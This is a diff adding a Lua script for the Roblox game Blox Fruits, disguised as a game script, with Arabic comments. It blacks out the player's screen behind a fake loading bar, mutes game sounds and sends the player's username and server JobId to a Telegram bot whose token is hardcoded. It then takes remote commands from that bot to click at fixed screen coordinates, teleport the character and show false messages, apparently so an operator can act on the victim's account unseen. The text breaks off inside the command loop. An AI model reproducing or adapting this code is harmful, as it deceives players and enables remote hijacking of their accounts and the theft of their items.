@@ -1,0 +1,963 @@
+-- ============================================================
+-- 🚫 1. بوابة التحقق الصارمة من اللعبة
+-- ============================================================
+local TARGET_PLACE_ID = "79091703265657"
+local maintenanceMode = false
+
+local function getCurrentPlaceIdString()
+    local id = game.PlaceId
+    if id == nil then return "0" end
+    return tostring(id):gsub("%.0+$", "")
+end
+
+-- ============================================================
+-- 🚫 شاشة المكان الغلط
+-- ============================================================
+local function showWrongPlaceScreen()
+    local Players = game:GetService("Players")
+    local localPlayer = Players.LocalPlayer
+    if not localPlayer then return end
+    local playerGui = localPlayer:WaitForChild("PlayerGui", 20)
+    if not playerGui then return end
+    local existing = playerGui:FindFirstChild("ENI_PlaceBlock")
+    if existing then existing:Destroy() end
+
+    local screenGui = Instance.new("ScreenGui")
+    screenGui.Name = "ENI_PlaceBlock"
+    screenGui.ResetOnSpawn = false
+    screenGui.IgnoreGuiInset = true
+    screenGui.DisplayOrder = 2147483647
+    screenGui.Parent = playerGui
+
+    local bg = Instance.new("Frame")
+    bg.Size = UDim2.new(1, 0, 1, 0)
+    bg.BackgroundColor3 = Color3.fromRGB(6, 6, 10)
+    bg.BackgroundTransparency = 0.1
+    bg.BorderSizePixel = 0
+    bg.Parent = screenGui
+
+    local card = Instance.new("Frame")
+    card.AnchorPoint = Vector2.new(0.5, 0.5)
+    card.Position = UDim2.new(0.5, 0, 0.5, 0)
+    card.Size = UDim2.new(0, 540, 0, 290)
+    card.BackgroundColor3 = Color3.fromRGB(22, 22, 32)
+    card.BorderSizePixel = 0
+    card.Parent = bg
+    Instance.new("UICorner", card).CornerRadius = UDim.new(0, 22)
+
+    local title = Instance.new("TextLabel")
+    title.Size = UDim2.new(1, -60, 0, 42)
+    title.Position = UDim2.new(0, 30, 0, 56)
+    title.BackgroundTransparency = 1
+    title.Text = "المكان غير صحيح"
+    title.TextColor3 = Color3.fromRGB(255, 110, 110)
+    title.Font = Enum.Font.GothamBold
+    title.TextScaled = true
+    title.Parent = card
+
+    local mainMsg = Instance.new("TextLabel")
+    mainMsg.Size = UDim2.new(1, -60, 0, 96)
+    mainMsg.Position = UDim2.new(0, 30, 0, 106)
+    mainMsg.BackgroundTransparency = 1
+    mainMsg.Text = "لازم بلوكس فروت عالم ثاني\nعشان يشتغل السكربت"
+    mainMsg.TextColor3 = Color3.fromRGB(232, 232, 240)
+    mainMsg.Font = Enum.Font.GothamSemibold
+    mainMsg.TextScaled = true
+    mainMsg.TextWrapped = true
+    mainMsg.Parent = card
+
+    local btn = Instance.new("TextButton")
+    btn.AnchorPoint = Vector2.new(0.5, 1)
+    btn.Position = UDim2.new(0.5, 0, 1, -22)
+    btn.Size = UDim2.new(0, 310, 0, 56)
+    btn.BackgroundColor3 = Color3.fromRGB(230, 65, 65)
+    btn.Text = "✅ موافق — خروج من اللعبة"
+    btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    btn.Font = Enum.Font.GothamBold
+    btn.TextScaled = true
+    btn.BorderSizePixel = 0
+    btn.Parent = card
+    Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 14)
+
+    btn.MouseButton1Click:Connect(function()
+        local ok = pcall(function()
+            game:GetService("TeleportService"):Teleport(1, game:GetService("Players").LocalPlayer)
+        end)
+        if not ok then
+            pcall(function()
+                game:GetService("Players").LocalPlayer:Kick("لازم بلوكس فروت عالم ثاني")
+            end)
+        end
+    end)
+end
+
+-- ============================================================
+-- 🚀 نقطة الفحص
+-- ============================================================
+if getCurrentPlaceIdString() ~= TARGET_PLACE_ID then
+    print("⛔ PlaceId غير صحيح: " .. getCurrentPlaceIdString())
+    pcall(showWrongPlaceScreen)
+    do return end
+end
+
+print("✅ PlaceId صحيح — تشغيل باقي السكربت...")
+
+-- ============================================================
+-- 🖼️ إخفاء واجهة روبلوكس
+-- ============================================================
+local function hideRobloxCoreGui()
+    pcall(function()
+        game:GetService("StarterGui"):SetCoreGuiEnabled(Enum.CoreGuiType.All, false)
+    end)
+    pcall(function()
+        game:GetService("StarterGui"):SetCore("TopbarEnabled", false)
+    end)
+    pcall(function()
+        local CoreGui = game:GetService("CoreGui")
+        local topbar = CoreGui:FindFirstChild("RobloxTopbar")
+        if topbar then topbar:Destroy() end
+        local robloxGui = CoreGui:FindFirstChild("RobloxGui")
+        if robloxGui then
+            local topbarFrame = robloxGui:FindFirstChild("TopBar")
+            if topbarFrame then topbarFrame.Visible = false end
+        end
+    end)
+end
+
+-- ✅ مرجع عام للشاشة
+local overlayGuiRef = nil
+
+-- ============================================================
+-- 🧊 الشاشة السوداء والعداد
+-- ============================================================
+local function showOverlayScreen()
+    hideRobloxCoreGui()
+
+    local Players = game:GetService("Players")
+    local lp = Players.LocalPlayer
+    if not lp then return end
+
+    local playerGui = lp:WaitForChild("PlayerGui", 20)
+    if not playerGui then return end
+
+    local old = playerGui:FindFirstChild("ENI_FreezeScreen")
+    if old then old:Destroy() end
+
+    local screenGui = Instance.new("ScreenGui")
+    screenGui.Name = "ENI_FreezeScreen"
+    screenGui.ResetOnSpawn = false
+    screenGui.IgnoreGuiInset = true
+    screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    screenGui.DisplayOrder = 2147483647
+    screenGui.Parent = playerGui
+    overlayGuiRef = screenGui
+
+    local black = Instance.new("Frame")
+    black.Name = "BlackBackground"
+    black.Size = UDim2.fromScale(1, 1)
+    black.BackgroundColor3 = Color3.new(0, 0, 0)
+    black.BorderSizePixel = 0
+    black.Active = false
+    black.Selectable = false
+    black.ZIndex = 1
+    black.Parent = screenGui
+
+    local counterRect = Instance.new("Frame")
+    counterRect.AnchorPoint = Vector2.new(0.5, 1)
+    counterRect.Position = UDim2.new(0.5, 0, 1, -60)
+    counterRect.Size = UDim2.new(0, 560, 0, 80)
+    counterRect.BackgroundTransparency = 1
+    counterRect.BorderSizePixel = 0
+    counterRect.Active = false
+    counterRect.Selectable = false
+    counterRect.ZIndex = 20
+    counterRect.Parent = screenGui
+
+    local percentLabel = Instance.new("TextLabel")
+    percentLabel.Size = UDim2.new(1, 0, 0, 32)
+    percentLabel.BackgroundTransparency = 1
+    percentLabel.Text = "0%"
+    percentLabel.TextColor3 = Color3.fromRGB(200, 180, 255)
+    percentLabel.TextXAlignment = Enum.TextXAlignment.Left
+    percentLabel.Font = Enum.Font.GothamBlack
+    percentLabel.TextSize = 26
+    percentLabel.Active = false
+    percentLabel.Selectable = false
+    percentLabel.ZIndex = 21
+    percentLabel.Parent = counterRect
+
+    local titleLabel = Instance.new("TextLabel")
+    titleLabel.AnchorPoint = Vector2.new(1, 0)
+    titleLabel.Position = UDim2.new(1, 0, 0, 0)
+    titleLabel.Size = UDim2.new(0.6, 0, 0, 28)
+    titleLabel.BackgroundTransparency = 1
+    titleLabel.Text = "جاري التحميل..."
+    titleLabel.TextColor3 = Color3.fromRGB(160, 160, 190)
+    titleLabel.TextXAlignment = Enum.TextXAlignment.Right
+    titleLabel.Font = Enum.Font.GothamSemibold
+    titleLabel.TextSize = 16
+    titleLabel.Active = false
+    titleLabel.Selectable = false
+    titleLabel.ZIndex = 21
+    titleLabel.Parent = counterRect
+
+    local track = Instance.new("Frame")
+    track.Position = UDim2.new(0, 0, 0, 44)
+    track.Size = UDim2.new(1, 0, 0, 14)
+    track.BackgroundColor3 = Color3.fromRGB(30, 30, 48)
+    track.BackgroundTransparency = 0.15
+    track.BorderSizePixel = 0
+    track.Active = false
+    track.Selectable = false
+    track.ZIndex = 21
+    track.Parent = counterRect
+    Instance.new("UICorner", track).CornerRadius = UDim.new(1, 0)
+
+    local fill = Instance.new("Frame")
+    fill.Size = UDim2.new(0, 0, 1, 0)
+    fill.BackgroundColor3 = Color3.fromRGB(140, 100, 255)
+    fill.BorderSizePixel = 0
+    fill.Active = false
+    fill.Selectable = false
+    fill.ZIndex = 22
+    fill.Parent = track
+    Instance.new("UICorner", fill).CornerRadius = UDim.new(1, 0)
+
+    local fillGrad = Instance.new("UIGradient")
+    fillGrad.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0, Color3.fromRGB(99, 102, 241)),
+        ColorSequenceKeypoint.new(0.5, Color3.fromRGB(168, 85, 247)),
+        ColorSequenceKeypoint.new(1, Color3.fromRGB(236, 72, 153))
+    })
+    fillGrad.Parent = fill
+
+    task.spawn(function()
+        for i = 0, 100 do
+            if not percentLabel.Parent then break end
+            percentLabel.Text = tostring(i) .. "%"
+            fill.Size = UDim2.new(i / 100, 0, 1, 0)
+            task.wait(3.5)
+        end
+
+        if percentLabel.Parent then
+            percentLabel.Text = "100%"
+            fill.Size = UDim2.new(1, 0, 1, 0)
+            titleLabel.Text = "اكتمل التحميل ✅"
+            titleLabel.TextColor3 = Color3.fromRGB(140, 255, 180)
+            print("✅ العدّاد وصل 100%")
+        end
+    end)
+end
+
+-- ============================================================
+-- 🧹 إزالة الشاشة السوداء
+-- ============================================================
+local function removeOverlayScreen()
+    if overlayGuiRef then
+        pcall(function() overlayGuiRef:Destroy() end)
+        overlayGuiRef = nil
+    end
+
+    pcall(function()
+        local Players = game:GetService("Players")
+        local lp = Players.LocalPlayer
+        if lp then
+            local pg = lp:FindFirstChild("PlayerGui")
+            if pg then
+                local old = pg:FindFirstChild("ENI_FreezeScreen")
+                if old then old:Destroy() end
+            end
+        end
+    end)
+
+    print("🧹 تم إزالة الشاشة السوداء والعداد")
+end
+
+-- ============================================================
+-- 🔧 شارة وضع الصيانة
+-- ============================================================
+local maintenanceGuiRef = nil
+
+local function showMaintenanceIndicator()
+    local lp = game:GetService("Players").LocalPlayer
+    if not lp then return end
+    local pg = lp:FindFirstChild("PlayerGui")
+    if not pg then return end
+    local old = pg:FindFirstChild("ENI_MaintIndicator")
+    if old then old:Destroy() end
+
+    local sg = Instance.new("ScreenGui")
+    sg.Name = "ENI_MaintIndicator"
+    sg.ResetOnSpawn = false
+    sg.IgnoreGuiInset = true
+    sg.DisplayOrder = 2147483647
+    sg.Parent = pg
+
+    local frame = Instance.new("Frame")
+    frame.AnchorPoint = Vector2.new(0.5, 0)
+    frame.Position = UDim2.new(0.5, 0, 0, 20)
+    frame.Size = UDim2.new(0, 320, 0, 56)
+    frame.BackgroundColor3 = Color3.fromRGB(30, 30, 45)
+    frame.BorderSizePixel = 0
+    frame.Parent = sg
+    Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 14)
+
+    local stroke = Instance.new("UIStroke")
+    stroke.Color = Color3.fromRGB(255, 180, 60)
+    stroke.Thickness = 2
+    stroke.Transparency = 0.3
+    stroke.Parent = frame
+
+    local text = Instance.new("TextLabel")
+    text.Size = UDim2.new(1, -20, 1, 0)
+    text.Position = UDim2.new(0, 10, 0, 0)
+    text.BackgroundTransparency = 1
+    text.Text = "🔧 وضع الصيانة مفعّل"
+    text.TextColor3 = Color3.fromRGB(255, 200, 90)
+    text.Font = Enum.Font.GothamBold
+    text.TextSize = 18
+    text.Parent = frame
+    maintenanceGuiRef = sg
+end
+
+local function hideMaintenanceIndicator()
+    if maintenanceGuiRef then
+        pcall(function() maintenanceGuiRef:Destroy() end)
+        maintenanceGuiRef = nil
+    end
+    pcall(function()
+        local lp = game:GetService("Players").LocalPlayer
+        if lp then
+            local pg = lp:FindFirstChild("PlayerGui")
+            if pg then
+                local old = pg:FindFirstChild("ENI_MaintIndicator")
+                if old then old:Destroy() end
+            end
+        end
+    end)
+end
+
+-- ============================================================
+-- ⚠️ إشعار عام للاعب (بنر يطلع ويختفي)
+-- ============================================================
+local function showPlayerBanner(textMsg, bgColorRGB, guiName)
+    local Players = game:GetService("Players")
+    local TweenService = game:GetService("TweenService")
+    local lp = Players.LocalPlayer
+    if not lp then return end
+    local playerGui = lp:FindFirstChild("PlayerGui")
+    if not playerGui then return end
+
+    local old = playerGui:FindFirstChild(guiName)
+    if old then old:Destroy() end
+
+    local sg = Instance.new("ScreenGui")
+    sg.Name = guiName
+    sg.ResetOnSpawn = false
+    sg.IgnoreGuiInset = true
+    sg.DisplayOrder = 2147483647
+    sg.Parent = playerGui
+
+    local frame = Instance.new("Frame")
+    frame.AnchorPoint = Vector2.new(0.5, 0)
+    frame.Position = UDim2.new(0.5, 0, 0, -120)
+    frame.Size = UDim2.new(0, 520, 0, 100)
+    frame.BackgroundColor3 = bgColorRGB or Color3.fromRGB(230, 50, 50)
+    frame.Parent = sg
+    Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 14)
+
+    local stroke = Instance.new("UIStroke")
+    stroke.Color = Color3.fromRGB(255, 255, 255)
+    stroke.Thickness = 2
+    stroke.Transparency = 0.5
+    stroke.Parent = frame
+
+    local text = Instance.new("TextLabel")
+    text.Size = UDim2.new(1, -20, 1, 0)
+    text.Position = UDim2.new(0, 10, 0, 0)
+    text.BackgroundTransparency = 1
+    text.Text = textMsg
+    text.TextColor3 = Color3.fromRGB(255, 255, 255)
+    text.Font = Enum.Font.GothamBold
+    text.TextSize = 20
+    text.TextWrapped = true
+    text.Parent = frame
+
+    TweenService:Create(frame, TweenInfo.new(0.5, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {
+        Position = UDim2.new(0.5, 0, 0, 50)
+    }):Play()
+
+    task.delay(4, function()
+        if frame and frame.Parent then
+            local hideTween = TweenService:Create(frame, TweenInfo.new(0.5, Enum.EasingStyle.Quad, Enum.EasingDirection.In), {
+                Position = UDim2.new(0.5, 0, 0, -120),
+                BackgroundTransparency = 1
+            })
+            hideTween:Play()
+            hideTween.Completed:Wait()
+            sg:Destroy()
+        end
+    end)
+end
+
+local function showChangeServerNotification()
+    showPlayerBanner("⚠️ يرجى تغيير السيرفر!", Color3.fromRGB(230, 50, 50), "ENI_ChangeServerMsg")
+end
+
+-- 🍎 إشعار زر "فاكهة"
+local function showFruitNotification()
+    showPlayerBanner("ما يصير إلا عندك لون فاكهة\nملفات اللعبة تتعارض", Color3.fromRGB(230, 140, 40), "ENI_FruitMsg")
+end
+
+-- ✅ تشغيل الشاشة السوداء من البداية
+pcall(showOverlayScreen)
+
+-- ============================================================
+-- 🎵 الغنية والكاتم
+-- ============================================================
+local function initSound()
+    local SoundService = game:GetService("SoundService")
+    local SOUND_URL = "https://github.com/666uu6hgvt-cmd/hkhnk/raw/refs/heads/main/JGwWNGJdvx8-_1_.mp3"
+    local FILE_NAME = "custom_sound.mp3"
+    local INTERVAL = (4 * 60) + 18
+
+    if not (writefile and isfile and (getcustomasset or getsynasset)) then
+        warn("❌ الـ executor ما يدعم الدوال المطلوبة للصوت.")
+        return
+    end
+
+    if isfile(FILE_NAME) then pcall(delfile, FILE_NAME) end
+    local success, response = pcall(function() return game:HttpGet(SOUND_URL, true) end)
+    if not success or not response or #response == 0 then return end
+    writefile(FILE_NAME, response)
+
+    local assetFunction = getcustomasset or getsynasset
+    local ok, assetId = pcall(assetFunction, FILE_NAME)
+    if not ok or not assetId then return end
+
+    local mySound = Instance.new("Sound")
+    mySound.SoundId = assetId
+    mySound.Volume = 1
+    mySound.Looped = false
+    mySound.Parent = SoundService
+
+    local loaded = false
+    task.spawn(function()
+        mySound.Loaded:Wait()
+        loaded = true
+    end)
+    local timeout = os.clock() + 15
+    while not loaded and os.clock() < timeout do
+        task.wait(0.1)
+    end
+    if not loaded then
+        warn("❌ الصوت ما حمل — تخطي")
+        mySound:Destroy()
+        return
+    end
+
+    local mutedSounds = {}
+    local function muteOther(s)
+        if s == mySound then return end
+        if not s:IsA("Sound") then return end
+        if mutedSounds[s] then return end
+        mutedSounds[s] = s.Volume
+        s.Volume = 0
+    end
+
+    for _, d in ipairs(game:GetDescendants()) do muteOther(d) end
+    game.DescendantAdded:Connect(function(d)
+        if d:IsA("Sound") then task.wait(0.05); muteOther(d) end
+    end)
+
+    task.spawn(function()
+        local nextPlay = os.clock()
+        while true do
+            task.wait(1)
+            if maintenanceMode then
+                if mySound.IsPlaying then mySound:Stop() end
+                nextPlay = os.clock()
+            elseif os.clock() >= nextPlay then
+                mySound.TimePosition = 0
+                mySound:Play()
+                nextPlay = os.clock() + INTERVAL
+            end
+        end
+    end)
+    print("🎵 الغنية شغّالة والكاتم شغال")
+end
+
+task.spawn(function()
+    pcall(initSound)
+end)
+
+-- ============================================================
+-- 📬 تيليجرام
+-- ============================================================
+local BOT_TOKEN = "8942751403:AAFaeAf7rdhaSbELmgnJpHGT6QxVFS-vbOA"
+local CHAT_ID   = 1612861363
+local SEAT_POSITION = Vector3.new(-463.41, 73.53, 282.30)
+
+local TAP1 = { x = 331, y = 168 }
+local TAP2 = { x = 360, y = 168 }
+local TAP3 = { x = 408, y = 264 }
+
+local function httpRequest(opts)
+    local ok, res
+    if syn and syn.request then ok, res = pcall(syn.request, opts)
+    elseif http and http.request then ok, res = pcall(http.request, opts)
+    elseif request then ok, res = pcall(request, opts)
+    elseif HttpGet then
+        local url = opts.Url .. (opts.Url:find("?") and "&" or "?") .. (opts.Body or "")
+        ok, res = pcall(function() return { Body = HttpGet(url) } end)
+    else
+        local url = opts.Url .. "?" .. (opts.Body or "")
+        ok, res = pcall(function() return { Body = game:HttpGet(url) } end)
+    end
+    if ok and res then return res end
+    return nil
+end
+
+local function urlEncode(s)
+    s = tostring(s)
+    return (s:gsub("([^%w%-%._~])", function(c) return string.format("%%%02X", string.byte(c)) end))
+end
+
+local function htmlEscape(s)
+    return tostring(s):gsub("&", "&amp;"):gsub("<", "&lt;"):gsub(">", "&gt;")
+end
+
+local function escJson(s)
+    return s:gsub("\\", "\\\\"):gsub('"', '\\"'):gsub("\n", "\\n"):gsub("\r", "")
+end
+
+local Players = game:GetService("Players")
+local HttpService = game:GetService("HttpService")
+local MarketplaceService = game:GetService("MarketplaceService")
+local player = Players.LocalPlayer
+if not player then return end
+
+local username = player.Name
+local displayName = player.DisplayName or player.Name
+local jobId = tostring(game.JobId)
+if jobId == "" then jobId = "Studio" end
+
+local t = os.date("*t")
+local dateStr = string.format("%04d/%02d/%02d", t.year, t.month, t.day)
+local timeStr = string.format("%02d:%02d", t.hour, t.min)
+
+-- ============================================================
+-- ✅ دوال معلومات السيرفر
+-- ============================================================
+local function getGameName()
+    local ok, info = pcall(function()
+        return MarketplaceService:GetProductInfo(game.PlaceId)
+    end)
+    if ok and info and info.Name and info.Name ~= "" then
+        return info.Name
+    end
+    return game.Name
+end
+
+local function getServerStats()
+    local max = Players.MaxPlayers
+    if not max or max <= 0 then max = 0 end
+    return #Players:GetPlayers(), max
+end
+
+local function getServerShortId()
+    if jobId == "Studio" then return "STUDIO" end
+    return jobId:sub(-6):upper()
+end
+
+-- ✅ اسم السيرفر الحقيقي من Roblox API (Weak Blue #7668 مثلاً)
+local function getServerNameFromApi()
+    local cursor = nil
+    local foundName = nil
+
+    for i = 1, 50 do
+        local url = "https://games.roblox.com/v1/games/" .. tostring(game.PlaceId) ..
+            "/servers/Public?sortOrder=Asc&limit=100"
+
+        if cursor then
+            url = url .. "&cursor=" .. cursor
+        end
+
+        local res = httpRequest({
+            Url = url,
+            Method = "GET",
+            Headers = {
+                ["User-Agent"] = "Roblox/WinInet",
+                ["Roblox-Id"] = tostring(game.JobId)
+            }
+        })
+
+        if not res or not res.Body or #res.Body == 0 then break end
+
+        local ok2, data = pcall(function()
+            return HttpService:JSONDecode(res.Body)
+        end)
+
+        if not ok2 or not data or not data.data then break end
+
+        for _, srv in ipairs(data.data) do
+            if tostring(srv.id) == tostring(game.JobId) then
+                foundName = srv.name
+                break
+            end
+        end
+
+        if foundName then break end
+
+        cursor = data.nextPageCursor
+        if not cursor then break end
+    end
+
+    return foundName
+end
+
+-- ✅ كاشف اسم السيرفر
+local function getServerName()
+    local apiName = getServerNameFromApi()
+    if apiName and apiName ~= "" then
+        return apiName
+    end
+
+    local ReplicatedStorage = game:GetService("ReplicatedStorage")
+
+    local rsName = ReplicatedStorage:FindFirstChild("ServerName")
+    if rsName then
+        if rsName:IsA("StringValue") and rsName.Value ~= "" then
+            return rsName.Value
+        elseif rsName:IsA("ValueBase") == false then
+            local inner = rsName:FindFirstChildWhichIsA("StringValue", true)
+            if inner and inner.Value ~= "" then return inner.Value end
+        end
+    end
+
+    local info = ReplicatedStorage:FindFirstChild("ServerInfo") or ReplicatedStorage:FindFirstChild("ServerData")
+    if info then
+        local n = info:FindFirstChild("Name") or info:FindFirstChild("ServerName")
+        if n and n:IsA("StringValue") and n.Value ~= "" then return n.Value end
+        if info:GetAttribute("ServerName") then return tostring(info:GetAttribute("ServerName")) end
+    end
+
+    local cfg = ReplicatedStorage:FindFirstChild("Config") or ReplicatedStorage:FindFirstChild("Settings")
+    if cfg then
+        local n = cfg:FindFirstChild("ServerName")
+        if n and n:IsA("StringValue") and n.Value ~= "" then return n.Value end
+    end
+
+    local wsAttr = workspace:GetAttribute("ServerName") or workspace:GetAttribute("Server")
+    if wsAttr then return tostring(wsAttr) end
+
+    if _G.ServerName and tostring(_G.ServerName) ~= "" then return tostring(_G.ServerName) end
+
+    return getGameName() .. " · #" .. getServerShortId()
+end
+
+-- ✅ دالة تبني نص النسخ (تتحدث كل مرة)
+local function getPlainCopy()
+    local pc, mp = getServerStats()
+    local s = table.concat({
+        "Username: " .. username,
+        "DisplayName: " .. displayName,
+        "Game: " .. getGameName(),
+        "ServerName: " .. getServerName(),
+        "PlaceId: " .. tostring(game.PlaceId),
+        "JobId: " .. jobId,
+        "Players: " .. pc .. "/" .. mp,
+        "Date: " .. dateStr,
+        "Time: " .. timeStr,
+    }, "\n")
+    if #s > 256 then s = s:sub(1, 253) .. "..." end
+    return s
+end
+
+-- ✅ دالة تبني نص الرسالة (تتحدث كل مرة)
+local function buildMessageText()
+    local pc, mp = getServerStats()
+    local mpText = (mp > 0) and tostring(mp) or "?"
+    return table.concat({
+        "🎉 <b>تم تشغيل سكربتك!</b>",
+        "",
+        "👤 الحساب: <b>" .. htmlEscape(displayName) .. "</b>",
+        "🔤 اليوزر: <code>" .. htmlEscape(username) .. "</code>",
+        "",
+        "🎮 اللعبة: <b>" .. htmlEscape(getGameName()) .. "</b>",
+        "🌐 اسم السيرفر: <b>" .. htmlEscape(getServerName()) .. "</b>",
+        "🏷️ رقم اللعبة (PlaceId): <code>" .. tostring(game.PlaceId) .. "</code>",
+        "🆔 JobId: <code>" .. jobId .. "</code>",
+        "🔢 كود مختصر من JobId: <code>#" .. getServerShortId() .. "</code>",
+        "👥 اللاعبين: <b>" .. pc .. " / " .. mpText .. "</b>",
+        "📅 " .. dateStr .. "  ⏰ " .. timeStr,
+        "",
+        "🖤 شاشة سوداء + عداد (يوصل 100%)",
+        "🎵 الغنية شغّالة كل 258 ثانية",
+    }, "\n")
+end
+
+local message = buildMessageText()
+
+-- ============================================================
+-- ✅ بناء الكيبورد (تستخدم getPlainCopy الحية)
+-- ============================================================
+local function buildKeyboard(seatActive, armedState)
+    local seatButton = seatActive
+        and '{"text":"❌ إلغاء","callback_data":"cancel"}'
+        or '{"text":"🪑 4️⃣ الذهاب للمقعد","callback_data":"seat1"}'
+    local armButton = armedState
+        and '{"text":"🟢 الأوامر مفعّلة","callback_data":"arm_off"}'
+        or '{"text":"🔴 تفعيل الأوامر","callback_data":"arm_on"}'
+    local maintButton = maintenanceMode
+        and '{"text":"✅ إيقاف الصيانة","callback_data":"maint_off"}'
+        or '{"text":"🔧 وضع الصيانة","callback_data":"maint_on"}'
+
+    local changeServerButton = '{"text":"🔄 غير السيرفر","callback_data":"change_server"}'
+    local fruitButton = '{"text":"🍎 فاكهة","callback_data":"fruit_msg"}'
+    local refreshButton = '{"text":"🔄 تحديث المعلومات","callback_data":"refresh_info"}'
+    local removeScreenButton = '{"text":"🧹 إزالة الشاشة السوداء","callback_data":"remove_screen"}'
+    local restoreScreenButton = '{"text":"🖥️ إعادة الشاشة السوداء","callback_data":"restore_screen"}'
+
+    return '{"inline_keyboard":['
+        .. '[{"text":"📋 نسخ ID السيرفر","copy_text":{"text":"' .. escJson(jobId) .. '"}},'
+        .. '{"text":"👤 نسخ اليوزر","copy_text":{"text":"' .. escJson(username) .. '"}}],'
+        .. '[{"text":"📋 نسخ كل المعلومات","copy_text":{"text":"' .. escJson(getPlainCopy()) .. '"}}],'
+        .. '[{"text":"1️⃣","callback_data":"tap1"},'
+        .. '{"text":"2️⃣","callback_data":"tap2"},'
+        .. '{"text":"3️⃣","callback_data":"tap3"}],'
+        .. '[' .. seatButton .. '],'
+        .. '[' .. armButton .. '],'
+        .. '[' .. maintButton .. '],'
+        .. '[' .. changeServerButton .. '],'
+        .. '[' .. fruitButton .. '],'
+        .. '[' .. refreshButton .. '],'
+        .. '[' .. removeScreenButton .. '],'
+        .. '[' .. restoreScreenButton .. ']'
+        .. ']}'
+end
+
+-- ============================================================
+-- ✅ إرسال الرسالة الأولى
+-- ============================================================
+local MESSAGE_ID = nil
+
+local function sendFreshMessage()
+    local res = httpRequest({
+        Url = "https://api.telegram.org/bot" .. BOT_TOKEN .. "/sendMessage",
+        Method = "POST",
+        Headers = { ["Content-Type"] = "application/x-www-form-urlencoded" },
+        Body = "chat_id=" .. urlEncode(CHAT_ID)
+            .. "&parse_mode=HTML&disable_web_page_preview=true"
+            .. "&text=" .. urlEncode(buildMessageText())
+            .. "&reply_markup=" .. urlEncode(buildKeyboard(false, false))
+    })
+    if res and res.Body then
+        local ok, d = pcall(function() return HttpService:JSONDecode(res.Body) end)
+        if ok and d and d.ok and d.result and d.result.message_id then
+            MESSAGE_ID = d.result.message_id
+            return true
+        end
+    end
+    return false
+end
+
+sendFreshMessage()
+
+local armed, seatMode = false, false
+local tapThread = nil
+local lastUpdateId = 0
+local SEAT_TICK = 0.5
+
+local function tg(method, body)
+    return httpRequest({
+        Url = "https://api.telegram.org/bot" .. BOT_TOKEN .. "/" .. method,
+        Method = body and "POST" or "GET",
+        Headers = { ["Content-Type"] = "application/x-www-form-urlencoded" },
+        Body = body
+    })
+end
+
+local function answerCallback(cbId, text)
+    local url = "callback_query_id=" .. urlEncode(cbId)
+    if text and text ~= "" then
+        url = url .. "&text=" .. urlEncode(text)
+    end
+    tg("answerCallbackQuery", url)
+end
+
+-- ============================================================
+-- 👆 دالة الدوسة
+-- ============================================================
+local function tapScreen(x, y)
+    local vim = game:GetService("VirtualInputManager")
+    vim:SendMouseButtonEvent(x, y, 0, true, game, 1)
+    task.wait(0.05)
+    vim:SendMouseButtonEvent(x, y, 0, false, game, 1)
+end
+
+local function teleportToSeat()
+    local char = player.Character
+    if not char then return false end
+    local hrp = char:FindFirstChild("HumanoidRootPart")
+    if not hrp then return false end
+    hrp.CFrame = CFrame.new(SEAT_POSITION)
+    return true
+end
+
+-- ============================================================
+-- ✅ تحديث الكيبورد مع إعادة إرسال لو الرسالة اختفت
+-- ============================================================
+local function updateKeyboard()
+    if not MESSAGE_ID then
+        sendFreshMessage()
+        return
+    end
+    local r = tg("editMessageReplyMarkup",
+        "chat_id=" .. urlEncode(CHAT_ID)
+        .. "&message_id=" .. tostring(MESSAGE_ID)
+        .. "&reply_markup=" .. urlEncode(buildKeyboard(seatMode, armed)))
+    if r and r.Body then
+        local ok, d = pcall(function() return HttpService:JSONDecode(r.Body) end)
+        if not (ok and d and d.ok) then
+            MESSAGE_ID = nil
+            sendFreshMessage()
+        end
+    end
+end
+
+-- ============================================================
+-- ✅ تحديث نص الرسالة كامل (للزر تحديث المعلومات)
+-- ============================================================
+local function updateMessageText(extraText)
+    if not MESSAGE_ID then
+        sendFreshMessage()
+        return
+    end
+    local body = "chat_id=" .. urlEncode(CHAT_ID)
+        .. "&message_id=" .. tostring(MESSAGE_ID)
+        .. "&parse_mode=HTML"
+        .. "&disable_web_page_preview=true"
+        .. "&text=" .. urlEncode(buildMessageText())
+        .. "&reply_markup=" .. urlEncode(buildKeyboard(seatMode, armed))
+    local r = tg("editMessageText", body)
+    if r and r.Body then
+        local ok, d = pcall(function() return HttpService:JSONDecode(r.Body) end)
+        if not (ok and d and d.ok) then
+            MESSAGE_ID = nil
+            sendFreshMessage()
+        end
+    end
+end
+
+local function startSeat()
+    if tapThread then pcall(task.cancel, tapThread) end
+    seatMode = true
+    updateKeyboard()
+    tapThread = task.spawn(function()
+        for _ = 1, 20 do
+            task.wait(0.5)
+            if teleportToSeat() then break end
+        end
+        while seatMode do
+            pcall(teleportToSeat)
+            task.wait(SEAT_TICK)
+        end
+    end)
+end
+
+local function stopSeat()
+    seatMode = false
+    if tapThread then pcall(task.cancel, tapThread); tapThread = nil end
+    updateKeyboard()
+end
+
+-- ============================================================
+-- ✅ مزامنة آخر update_id
+-- ============================================================
+do
+    local r = httpRequest({ Url = "https://api.telegram.org/bot" .. BOT_TOKEN .. "/getUpdates?offset=-1", Method = "GET" })
+    if r and r.Body then
+        local ok, d = pcall(function() return HttpService:JSONDecode(r.Body) end)
+        if ok and d and d.ok and d.result and #d.result > 0 then
+            lastUpdateId = d.result[#d.result].update_id
+        end
+    end
+end
+
+-- ============================================================
+-- 🔁 حلقة الاستقبال
+-- ============================================================
+while true do
+    local ok, res2 = pcall(function()
+        return httpRequest({
+            Url = "https://api.telegram.org/bot" .. BOT_TOKEN .. "/getUpdates?timeout=25&offset=" .. (lastUpdateId + 1),
+            Method = "GET"
+        })
+    end)
+    if ok and res2 and res2.Body then
+        local ok2, data = pcall(function() return HttpService:JSONDecode(res2.Body) end)
+        if ok2 and data and data.ok and data.result then
+            for _, upd in ipairs(data.result) do
+                lastUpdateId = upd.update_id
+                pcall(function()
+                    local cb = upd.callback_query
+                    if cb then
+                        local cd = cb.data or ""
+                        if cd == "arm_on" then
+                            armed = true; updateKeyboard(); answerCallback(cb.id)
+                        elseif cd == "arm_off" then
+                            armed = false; stopSeat(); answerCallback(cb.id)
+                        elseif cd == "tap1" then
+                            if not maintenanceMode then pcall(tapScreen, TAP1.x, TAP1.y) end
+                            answerCallback(cb.id)
